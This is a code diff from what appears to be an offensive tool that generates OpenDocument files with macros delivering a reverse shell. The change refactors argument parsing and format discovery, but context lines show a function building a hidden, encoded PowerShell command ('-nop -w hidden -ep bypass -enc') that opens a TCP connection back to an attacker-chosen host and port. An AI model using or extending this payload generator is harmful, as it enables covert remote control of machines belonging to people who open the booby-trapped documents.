@@ -6,7 +6,7 @@ import zipfile
 from tempfile import mkdtemp
 from time import sleep
 
-from . import odb, odg, odp, ods, odt, __name__ as prog
+from . import __name__ as prog
 
 
 def win_vbacall(rhost: str, port: int):
@@ -30,15 +30,19 @@ $stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()\
     payload = f"powershell.exe -nop -w hidden -ep bypass -enc {enc}"
     return vba, payload
 
-
-def main():
+def parse_args():
     import argparse
+    from types import ModuleType
 
-    format_opts = {
-        m.__name__.removeprefix(f"{prog}."): m
-        for m in [odb, odg, odp, ods, odt]
-        if callable(getattr(m, "macro_generate", None))
-    }
+    format_opts = {}
+    parent = sys.modules[prog]
+    for attr in getattr(parent, "__all__", []):
+        m = getattr(parent, attr)
+        if not isinstance(m, ModuleType):
+            continue
+        if not callable(getattr(m, "macro_generate", None)):
+            continue
+        format_opts[attr] = m
 
     parser = argparse.ArgumentParser(
         prog=prog,
@@ -81,7 +85,11 @@ def main():
     os_kind.add_argument("--windows", dest="os", const="windows", action="store_const")
     parser.set_defaults(os="windows")
 
-    args = parser.parse_args()
+    return parser.parse_args()
+
+
+def main():
+    args = parse_args()
     print(f"[\x1b[32m+\x1b[0m] payload: {args.os} reverse shell", file=sys.stderr)
     if args.os == "windows":
         vbacall, payload = win_vbacall(args.rhost, args.port)
